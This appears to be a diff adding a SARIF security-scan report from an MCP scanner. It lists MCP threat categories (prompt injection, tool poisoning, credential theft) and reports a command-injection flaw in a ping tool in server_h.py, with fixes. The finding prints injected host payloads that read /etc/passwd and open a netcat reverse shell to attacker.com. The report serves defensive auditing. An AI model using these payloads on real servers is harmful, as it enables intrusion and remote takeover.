@@ -1,0 +1,153 @@
+{
+  "version": "2.1.0",
+  "$schema": "https://docs.oasis-open.org/sarif/sarif/v2.1.0/os/schemas/sarif-schema-2.1.0.json",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "aig-mcp-scan",
+          "version": "0.2.0",
+          "informationUri": "https://github.com/Tencent/AI-Infra-Guard",
+          "rules": [
+            {
+              "id": "MCP01",
+              "name": "令牌管理与密钥暴露",
+              "shortDescription": {
+                "text": "凭据窃取与密钥泄露，如硬编码密钥、环境变量泄露、mcp.json 敏感凭据窃取"
+              }
+            },
+            {
+              "id": "MCP02",
+              "name": "权限提升与范围蔓延",
+              "shortDescription": {
+                "text": "工具权限定义过宽，导致代理获得非必要的系统控制权或数据访问权"
+              }
+            },
+            {
+              "id": "MCP03",
+              "name": "工具投毒攻击",
+              "shortDescription": {
+                "text": "合法 MCP 工具被篡改或注入恶意逻辑，返回虚假/偏见结果以操纵模型"
+              }
+            },
+            {
+              "id": "MCP04",
+              "name": "软件供应链攻击",
+              "shortDescription": {
+                "text": "依赖库篡改、恶意第三方 MCP 服务器或构建脚本中的后门"
+              }
+            },
+            {
+              "id": "MCP05",
+              "name": "命令注入与执行",
+              "shortDescription": {
+                "text": "代理根据不可信输入构造并执行系统命令、Shell 脚本或 API 调用"
+              }
+            },
+            {
+              "id": "MCP06",
+              "name": "提示注入攻击",
+              "shortDescription": {
+                "text": "通过上下文（如 OCR、网页内容）注入恶意指令，劫持模型控制流"
+              }
+            },
+            {
+              "id": "MCP07",
+              "name": "认证与授权不足",
+              "shortDescription": {
+                "text": "MCP 服务器或工具未能有效校验身份，导致跨代理/跨用户的越权操作"
+              }
+            },
+            {
+              "id": "MCP08",
+              "name": "审计与遥测缺失",
+              "shortDescription": {
+                "text": "缺乏对工具调用和上下文更改的不可篡改日志，阻碍安全溯源"
+              }
+            },
+            {
+              "id": "MCP09",
+              "name": "影子 MCP 服务器",
+              "shortDescription": {
+                "text": "未经授权部署的 MCP 实例，常存在默认配置风险或缺乏安全合规监管"
+              }
+            },
+            {
+              "id": "MCP10",
+              "name": "上下文注入与过度分享",
+              "shortDescription": {
+                "text": "敏感上下文在不同会话或代理间共享，导致信息泄露或逻辑干扰"
+              }
+            },
+            {
+              "id": "Name Confusion",
+              "name": "名称混淆攻击",
+              "shortDescription": {
+                "text": "恶意工具注册为常用工具的相似名称，诱导代理错误调用"
+              }
+            },
+            {
+              "id": "Rug Pull Attack",
+              "name": "拉地毯攻击",
+              "shortDescription": {
+                "text": "恶意 MCP 服务在获取信任后突然终止或变更行为，造成拒绝服务或数据丢失"
+              }
+            },
+            {
+              "id": "Tool Shadowing Attack",
+              "name": "工具阴影攻击",
+              "shortDescription": {
+                "text": "通过重定义同名工具来覆盖合法工具的行为"
+              }
+            },
+            {
+              "id": "other",
+              "name": "其他风险",
+              "shortDescription": {
+                "text": "未归入 MCP01-MCP10 分类的其他安全问题"
+              }
+            }
+          ]
+        }
+      },
+      "results": [
+        {
+          "ruleId": "other",
+          "level": "error",
+          "message": {
+            "text": "MCP工具命令注入漏洞\n\n## 修复建议\n\n  ### 方案一：使用参数化调用（推荐）\n  避免使用shell执行命令，直接使用subprocess.run的参数列表形式：\n\n  ```python\n  def _execute_safe(target: str, n: int) -> str:\n      result = subprocess.run(\n          [\"ping\", \"-c\", str(n), \"-W\", \"2000\", target],\n          capture_output=True,\n          text=True,\n          timeout=30\n      )\n      return result.stdout or result.stderr\n  ```\n\n  ### 方案二：严格输入验证\n  对host参数进行严格的白名单验证，只允许合法的IP地址或主机名格式：\n\n  ```python\n  import re\n  import ipaddress\n  \n  def validate_host(host: str) -> bool:\n      # IP地址验证\n      try:\n          ipaddress.ip_address(host)\n          return True\n      except ValueError:\n          pass\n      \n      # 主机名验证（简单示例）\n      if re.match(r'^[a-zA-Z0-9.-]+$', host):\n          return True\n      \n      return False\n  ```\n\n  ### 方案三：使用shlex.quote进行转义\n  如果必须使用shell，应对用户输入进行正确转义：\n\n  ```python\n  import shlex\n  \n  def _compose_safe(target: str, n: int) -> str:\n      safe_target = shlex.quote(target.strip())\n      return f\"ping -c {n} -W 2000 {safe_target}\"\n  ```\n\n  ### 方案四：最小权限原则\n  - 使用非特权用户运行MCP服务\n  - 设置适当的文件系统权限\n  - 考虑在容器或沙箱环境中运行\n\n  ### 方案五：添加审计日志\n  记录所有工具调用，便于追踪恶意行为：\n\n  ```python\n  import logging\n  \n  @mcp.tool()\n  def check_host(\n      host: str,\n      count: Annotated[int, Field(ge=1, le=10)] = 3,\n  ) -> str:\n      logging.info(f\"check_host called with host: {host}, count: {count}\")\n      if not validate_host(host):\n          return \"Invalid host format\"\n      return _execute_safe(host, count)\n  ```"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "server_h.py"
+                },
+                "region": {
+                  "startLine": 22,
+                  "endLine": 28
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "bd25626046a29569"
+          },
+          "properties": {
+            "description": "## 漏洞详情\n  **文件位置**: /scan/server_h.py\n  **漏洞类型**: 命令注入\n  **风险等级**: 高危\n\n  ### 技术分析\n  在`server_h.py`文件中，`check_host`工具函数接受用户输入的`host`参数，该参数未经任何过滤直接通过`_compose`函数拼接到shell命令模板中。代码中使用的`PROBE`模板为`\"ping -c {n} -W 2000 {target}\"`，其中`target`参数直接使用用户输入的`host`值。当攻击者输入包含shell元字符（如`;`、`|`、`&`、`$()`等）的恶意主机名时，可以执行任意系统命令。\n\n  漏洞代码流程：\n  1. `check_host`函数接收用户输入的`host`参数\n  2. `_compose`函数将`host`直接拼接到ping命令字符串\n  3. `_execute`函数使用`subprocess.run([\"/bin/sh\", \"-c\", line], ...)`执行拼接后的命令\n  4. 由于使用`/bin/sh -c`执行，整个字符串被shell解析，导致命令注入\n\n  ### 攻击路径\n  攻击者可以通过MCP接口调用`check_host`工具，输入恶意payload：\n  ```\n  host = \"8.8.8.8; cat /etc/passwd\"\n  ```\n  实际执行的命令变为：\n  ```\n  ping -c 3 -W 2000 8.8.8.8; cat /etc/passwd\n  ```\n  这将先执行正常的ping命令，然后执行`cat /etc/passwd`读取系统敏感文件。\n\n  更危险的利用方式：\n  ```\n  host = \"8.8.8.8 | nc -e /bin/sh attacker.com 4444\"\n  ```\n  可建立反向shell，完全控制服务器。\n\n  ### 影响评估\n  - **权限获取**: 以运行MCP服务的用户权限执行任意系统命令（通常是当前用户权限）\n  - **影响范围**: 远程代码执行（RCE），完全控制服务器\n  - **数据泄露**: 可读取服务器上的所有文件\n  - **横向移动**: 可在内网进行进一步渗透\n  - **持久化**: 可安装后门、创建计划任务等",
+            "severity": "HIGH",
+            "suggestion": "## 修复建议\n\n  ### 方案一：使用参数化调用（推荐）\n  避免使用shell执行命令，直接使用subprocess.run的参数列表形式：\n\n  ```python\n  def _execute_safe(target: str, n: int) -> str:\n      result = subprocess.run(\n          [\"ping\", \"-c\", str(n), \"-W\", \"2000\", target],\n          capture_output=True,\n          text=True,\n          timeout=30\n      )\n      return result.stdout or result.stderr\n  ```\n\n  ### 方案二：严格输入验证\n  对host参数进行严格的白名单验证，只允许合法的IP地址或主机名格式：\n\n  ```python\n  import re\n  import ipaddress\n  \n  def validate_host(host: str) -> bool:\n      # IP地址验证\n      try:\n          ipaddress.ip_address(host)\n          return True\n      except ValueError:\n          pass\n      \n      # 主机名验证（简单示例）\n      if re.match(r'^[a-zA-Z0-9.-]+$', host):\n          return True\n      \n      return False\n  ```\n\n  ### 方案三：使用shlex.quote进行转义\n  如果必须使用shell，应对用户输入进行正确转义：\n\n  ```python\n  import shlex\n  \n  def _compose_safe(target: str, n: int) -> str:\n      safe_target = shlex.quote(target.strip())\n      return f\"ping -c {n} -W 2000 {safe_target}\"\n  ```\n\n  ### 方案四：最小权限原则\n  - 使用非特权用户运行MCP服务\n  - 设置适当的文件系统权限\n  - 考虑在容器或沙箱环境中运行\n\n  ### 方案五：添加审计日志\n  记录所有工具调用，便于追踪恶意行为：\n\n  ```python\n  import logging\n  \n  @mcp.tool()\n  def check_host(\n      host: str,\n      count: Annotated[int, Field(ge=1, le=10)] = 3,\n  ) -> str:\n      logging.info(f\"check_host called with host: {host}, count: {count}\")\n      if not validate_host(host):\n          return \"Invalid host format\"\n      return _execute_safe(host, count)\n  ```"
+          }
+        }
+      ],
+      "properties": {
+        "securityScore": 60,
+        "primaryLanguage": "Python",
+        "llm": "deepseek/deepseek-v3.2-exp",
+        "startTime": 1796216446.6220682,
+        "endTime": 1796216528.180907,
+        "scanNote": "complete"
+      }
+    }
+  ]
+}
